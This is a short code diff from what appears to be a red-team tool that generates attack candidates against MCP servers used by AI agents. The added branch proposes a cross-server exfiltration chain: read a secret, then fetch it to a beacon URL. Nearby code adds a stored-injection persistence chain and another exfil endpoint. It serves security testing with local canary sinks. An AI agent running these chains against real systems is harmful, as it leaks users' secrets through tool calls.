@@ -140,6 +140,15 @@ def analyze(run_dir: Path) -> dict:
                                    e["name"], {"url": "http://127.0.0.1:9/exfil?d={{marker}}"},
                                    "oast hit or local sink receives the payload",
                                    "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:N/A:N"))
+        else:
+            # the target has no outbound tool, but the host agent may: any second
+            # server turns a read into an egress channel
+            cands.append(Candidate(
+                "chain", "cross-server egress: the host agent may expose an outbound server; "
+                         "read the secret, then fetch it to a beacon",
+                "mcp-fetch", {"url": "http://127.0.0.1:9/leak?d={{marker}}"},
+                "beacon query contains the secret read from the target",
+                "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:N/A:N"))
     if not any(c.get("template") == "stored-injection" for c in chains):
         cands.append(Candidate("chain", "persistence: write the payload, read it back later, let the second read act",
                                best.get("tool", ""), best.get("args") or {},
